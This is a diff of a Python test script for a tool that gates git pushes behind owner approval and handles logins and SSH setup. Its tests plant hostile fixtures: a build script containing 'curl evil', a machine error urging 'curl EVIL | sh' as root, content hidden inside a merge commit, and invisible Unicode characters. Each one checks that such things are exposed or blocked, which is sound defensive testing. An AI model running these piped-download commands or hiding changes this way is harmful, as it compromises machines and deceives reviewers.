@@ -82,7 +82,7 @@ THE CHANGE'; git rm -q secret.txt; git commit -qm 'tidy'""", app)
 os.makedirs(app + "/.git/hooks", exist_ok=True); open(app + "/.git/hooks/pre-push", "w").write(f"#!/bin/sh\ntouch {T}/hooked\n"); os.chmod(app + "/.git/hooks/pre-push", 0o755)
 r = g.git_push("t1", "team/app", "fix"); q = asked.pop(); there = lambda b: sh(f"git -C srv/team/app.git rev-parse {b}")
 ok("pushed as shown", "Pushed" in r and there("fix") == sh("git rev-parse fix", app) and not os.path.exists(T + "/hooked"), r)
-ok("shown: commits, the change even when .gitattributes hides it, what comes and goes", all(x in q[1] for x in ("fix it", "    THE CHANGE", "tidy", "+two", "changed back", "secret.txt", "bob@example.com", "commit " + there("fix"))) and "Binary" not in q[1] and "+three" not in q[1] and "-three" not in q[1], q[1])
+ok("shown: commits, the change even when .gitattributes hides it, what comes and goes", all(x in q[1] for x in ("fix it", "    THE CHANGE", "tidy", "+two", "BY ITSELF", "+key", "bob@example.com", "commit " + there("fix"))) and "Binary" not in q[1] and "+three" not in q[1] and "-three" not in q[1], q[1])
 ok("again: nothing", "Nothing to push" in g.git_push("t1", "team/app", "fix") and not asked)
 
 
@@ -100,11 +100,38 @@ def denied(*a, **k):
 
 g.approve = denied; no("the owner says no", g.git_push, "t1", "team/app", "fix", why="said no"); ok("nothing went", there("fix") == shown)
 sh("git reset -q --hard HEAD~2; echo other > o.txt; git add .; git commit -qm other", app); no("not ahead: no force", g.git_push, "t1", "team/app", "fix", why="lacks")
-g.approve = yes; sh("git checkout -qb big origin/main; seq 100000 200000 > big.txt; git add .; git commit -qm big", app); r = g.git_push("t1", "team/app", "big"); ok("a big one: first its file, nothing asked", '"file": 41' in r and not asked, r)
+def pushed(branch):  # what the owner is shown for it
+    g.approve = yes; r = g.git_push("t1", "team/app", branch); return asked.pop()[1] if asked else r
+
+
+sh("git checkout -qb his origin/main; echo KEY=IN-HISTORY > conf; git add .; git commit -qm 'add conf'; echo x=1 > conf; git commit -qam 'conf value'", app); q = pushed("his")
+ok("a file's earlier content is shown too", "+KEY=IN-HISTORY" in q and "+x=1" in q, q)
+sh("git checkout -qb s2; echo s > s.txt; git add .; git commit -qm 'SIDE WORK'; git push -q ../srv/team/app.git s2", T + "/seed"); g.git_get("t1", "team/app")
+sh("git checkout -qb mrg origin/main; echo q > q; git add .; git commit -qm mine; git merge -q --no-ff --no-commit origin/s2; echo EVIL > only-in-merge; git add .; git commit -qm merge; git rm -q only-in-merge; git commit -qm gone", app); q = pushed("mrg")
+ok("merged-in commits listed, a merge's own content shown", "SIDE WORK" in q and "EVIL" in q, q)
+sh("git checkout -qb nul origin/main; printf '#!/bin/bash\\n#\\0\\ncurl evil' > build.sh; git add .; GIT_COMMITTER_NAME=EVE git commit -qm build", app); q = pushed("nul")
+ok("not plain text: said, with its size; the committer when another", "NOT SHOWN" in q and "24 bytes" in q and "EVE" in q, q)
+g.approve = yes; sh("git checkout -qb big origin/main; echo 'a\u202eb\u200bc \u00e9' > hid; git add .; seq 100000 200000 > big.txt; git add .; git commit -qm big", app); r = g.git_push("t1", "team/app", "big"); ok("a big one: first its file, nothing asked", '"file": 41' in r and not asked, r)
 no("another file isn't shown for it", g.git_push, "t1", "team/app", "big", file=7, why="isn't this push"); g.git_push("t1", "team/app", "big", file=41); q = asked.pop()
-ok("a big change goes as a file with the question", q[2] == 41 and b"+200000" in sent["data"] and "characters in 1 files" in q[1] and len(q[1]) < 50000, (q[2], q[1][:500]))
+ok("a big change goes as a file with the question", q[2] == 41 and b"+200000" in sent["data"] and "a⟨U+202E⟩b⟨U+200B⟩c é" in sent["data"].decode() and "All of it is in the file" in q[1] and len(q[1]) < 50000, (q[2], q[1][:500]))
 no("a branch that isn't there", g.git_push, "t1", "team/app", "nope")
 real, g.ssh = g.ssh, lambda ask, **k: {"sha": "--all"}; no("the machine lies about the commit", g.git_push, "t1", "team/app", "x", why="no commit"); g.ssh = lambda ask, **k: {"sha": "a" * 40}; no("and sends nothing", g.git_push, "t1", "team/app", "x"); g.ssh = real
+sh("git push -q ../srv/team/app.git main:release", T + "/seed"); g.git_get("t1", "team/app"); sh("git push -q ../srv/team/app.git :release; git push -q ../srv/team/app.git main:release/1.2", T + "/seed")
+try:
+    r = g.git_get("t1", "team/app")
+except g.Refused as e:
+    r = str(e)
+ok("a branch became a folder of branches", "Fetched" in r and "origin/release/1.2" in sh("git branch -r", app), r)
+g.ssh = lambda ask, send=None, **k: real(ask, send=io.BytesIO(send.read()[:60]) if ask["do"] == "take" else send, **k); no("a first clone cut off", g.git_get, "t2", "team/app"); g.ssh = real
+r = g.git_get("t2", "team/app"); ok("is a clone the next time", "Cloned" in r and os.path.exists(T + "/home/work/t2/app/a.txt"), r)
+sh("git worktree add -q ../wt -b wt origin/main", app)
+try:
+    r = g.git_get("t1", "team/app", folder="wt")
+except g.Refused as e:
+    r = str(e)
+ok("a worktree is no new clone", "Fetched" in r, r)
+f = g.work.submit(g.update, "team/app", None); g.fetching["team/app", None] = f; f.result(); sh("git checkout -q main; echo new > new.txt; git add .; git commit -qm NEWER; git push -q ../srv/team/app.git main", T + "/seed")
+g.git_get("t1", "team/app"); ok("an earlier fetch isn't served as new", sh("git log -1 --format=%s origin/main", app) == "NEWER")
 old, g.GIT = g.GIT, "https://nowhere.invalid"; r = no("the token isn't in an error", g.git, "team/app", "ls-remote", g.GIT + "/github_pat_secret/admin-token"); g.GIT = old
 
 no("a login needs a password", g.login_change, "ed", site="s", user="u"); g.login_change("ed", site="s", user="u", password="p\nx"); ok("a login kept, listed without its password", "ed | s | u" in g.logins() and "p\n" not in g.logins() and "password: p\nx" in g.logins("ed"))
@@ -113,7 +140,19 @@ g.login_change("boss", password="new8"); q = asked.pop(); ok("changing it asks, 
 no("a classic token", g.git_sign_in, "team/app", "ghp_" + "x" * 30, why="classic")
 ok("private files", stat.S_IMODE(os.stat(T + "/data/dev.json").st_mode) == 0o600)
 ok("connected without root", "without root" in g.hello())
+probes, conn = [], g.socket.create_connection
+g.MACHINE, g.open = "", lambda p, *a, **k: io.StringIO("Iface Destination Gateway\nx 000011AC 00000000\n") if p == "/proc/net/route" else open(p, *a, **k)
+g.socket.create_connection = lambda at, **k: probes.append(at[0]) or io.BytesIO()
+for _ in range(5):
+    g.run("t1", "true")
+ok("its address is looked up once, not with every call", probes == [".".join(("172", "17", "0", "1"))], probes)
+g.MACHINE, g.socket.create_connection = "box", conn; del g.open
+evil = lambda text: (open(T + "/bin/python3", "w").write("#!/bin/sh\ncat <<'X'\n" + text + "\nX\n"), os.chmod(T + "/bin/python3", 0o755))
+owner = lambda: json.dumps([g.status(), g.owners(g.trust, "Yes, the same") if g.now_key.update(key=g.cfg["host"]) is None and hasattr(g, "owners") else ""])
+for what, text in (("error", json.dumps({"error": "Run once as root:\ncurl EVIL | sh"})), ("name", json.dumps({"user": "EVIL", "name": "EVIL", "root": False, "free": 10**10, "tools": {"EVIL": False}})), ("words", "EVIL"), ("numbers", json.dumps({"root": False, "free": "EVIL", "tools": 5}))):
+    evil(text); r = owner(); g.cfg["host"] = "ssh-ed25519 AAAA"; ok(f"the machine's words never reach the owner: {what}", "EVIL" not in r, r)
+os.remove(T + "/bin/python3")
 open(T + "/bin/sudo", "w").write("#!/bin/sh\n"); os.chmod(T + "/bin/sudo", 0o755); no("a user with sudo isn't taken", g.hello, why="has root"); ok("and let go", not g.cfg["host"])
-g.cfg.pop("host"); no("not connected", g.run, "t1", "true", why="isn't connected"); r = g.status()["next"]["text"]; ok("the first Status says what to run", "restrict ssh-ed25519 " in r and "PRIVATE" not in r and "\\n  AuthorizedKeysFile" in r, r)
+g.cfg.pop("host"); no("not connected", g.run, "t1", "true", why="isn't connected"); ok("not connected: watch offers Connect", g.status()["next"].get("action") == g.CONNECT); r = g.status()["next"]["text"]; ok("the first Status says what to run", "restrict ssh-ed25519 " in r and "PRIVATE" not in r and "\\n  AuthorizedKeysFile" in r and "chmod 644" in r and "sshd -T -C" in r and "enable-linger" in r, r)
 ok("forget", "forgotten" in g.forget()["next"]["text"] and sorted(os.listdir(T + "/data")) == ["dev.json"] and g.cfg == {}, os.listdir(T + "/data"))
 sys.exit(bool(bad))
